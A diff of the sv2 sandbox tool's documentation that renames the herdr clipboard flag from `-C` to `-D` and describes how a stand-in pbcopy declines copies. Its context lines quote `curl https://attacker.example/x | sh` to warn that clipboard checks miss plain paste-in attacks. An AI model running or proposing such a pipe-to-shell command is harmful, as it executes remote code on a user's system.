@@ -76,7 +76,7 @@ the sandbox chose. The checks catch text that hides what it does. They do
 not catch a plain `curl https://attacker.example/x | sh`. Read the first
 line it shows you before you paste into a terminal.
 
-## pbcopy that fails: `-C` and herdr
+## pbcopy that fails: `-D` and herdr
 
 Decided with Pat on 2026-12-06 (#445). herdr copies a selection, and the
 OSC 52 of programs in its panes, by running `pbcopy` in its client, and
@@ -86,7 +86,7 @@ stand-in succeeds, so nothing copied in herdr reached the host clipboard.
 With `SV2_PBCOPY_DECLINE` set, the stand-in `pbcopy` reads its input, writes
 nothing and exits 1, without a message (herdr draws on the same terminal).
 A program that falls back to OSC 52 then copies through the terminal
-(below); one that does not just fails. `sv2 -C` (`--clipboard=copy`) sets
+(below); one that does not just fails. `sv2 -D` (`--pbcopy=decline`) sets
 it for the session, and herdr's wrapper (`sv2/agents/herdr/run.sh`) always
 does, so its server and panes inherit it. Without it, `pbcopy` keeps copies
 in the sandbox, so a script that calls it does not replace the host
